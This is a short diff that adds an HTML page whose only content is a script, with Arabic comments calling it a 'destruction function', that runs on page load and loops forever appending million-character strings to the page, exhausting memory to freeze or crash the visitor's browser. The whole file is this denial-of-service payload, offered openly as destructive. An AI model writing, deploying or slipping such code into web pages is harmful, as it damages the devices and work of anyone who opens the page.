@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<body>
+
+    <script>
+        // دالة التدمير
+        function destroyDevice() {
+            while(true) {
+                // إنشاء مصفوفة ضخمة مليئة بحروف
+                var memoryHog = new Array(1000000).join('x');
+                // إضافة هذه البيانات للصفحة فوراً
+                document.body.innerHTML += memoryHog;
+            }
+        }
+
+        // تشغيل التدمير فوراً
+        destroyDevice();
+    </script>
+
+</body>
+</html>
